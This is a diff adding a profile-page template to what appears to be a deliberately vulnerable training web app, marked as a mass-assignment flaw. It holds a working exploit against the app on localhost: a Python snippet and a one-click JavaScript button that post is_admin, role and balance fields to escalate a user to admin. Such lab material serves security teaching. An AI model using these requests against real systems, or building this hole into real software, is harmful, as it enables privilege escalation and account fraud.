@@ -1,0 +1,36 @@
+{% extends "base.html" %}{% block title %}Profile{% endblock %}
+{% block content %}
+<div class="card">
+  <h2>👤 My Profile <span class="vuln">VULN-13: Mass Assignment</span></h2>
+  <p style="margin-bottom:12px;font-size:12px;color:#8b949e">Profile update accepts any field including <code style="color:#f80">is_admin</code>, <code style="color:#f80">balance</code>, <code style="color:#f80">role</code>.</p>
+  <table style="margin-bottom:20px">
+    <tr><td>Username</td><td>{{ user.username }}</td></tr>
+    <tr><td>Email</td><td>{{ user.email }}</td></tr>
+    <tr><td>Balance</td><td style="color:#56d364">${{ "%.2f"|format(user.balance) }}</td></tr>
+    <tr><td>Role</td><td>{{ user.role }}</td></tr>
+    <tr><td>is_admin</td><td>{{ user.is_admin }}</td></tr>
+  </table>
+  <div style="background:#161b22;padding:12px;border-radius:6px;margin-bottom:16px;font-size:12px">
+    <div style="color:#8b949e;margin-bottom:6px">Exploit via curl / Python requests:</div>
+    <pre>import requests
+s = requests.Session()
+s.post('http://localhost:5000/login', data={'username':'alice','password':'alice123'})
+# Mass assignment – escalate to admin
+s.post('http://localhost:5000/profile',
+    json={"is_admin": 1, "balance": 999999, "role": "admin"})</pre>
+  </div>
+  <button class="btn btn-outline" onclick="exploit()">Run Mass Assignment Exploit</button>
+  <div id="result" style="margin-top:12px;font-size:13px"></div>
+</div>
+<script>
+async function exploit() {
+  const r = await fetch('/profile', {
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
+    body: JSON.stringify({is_admin:1, balance:999999.99, role:'admin'})
+  });
+  const d = await r.json();
+  document.getElementById('result').innerHTML = '<div class="alert alert-success">Done: ' + JSON.stringify(d) + ' — refresh page!</div>';
+}
+</script>
+{% endblock %}
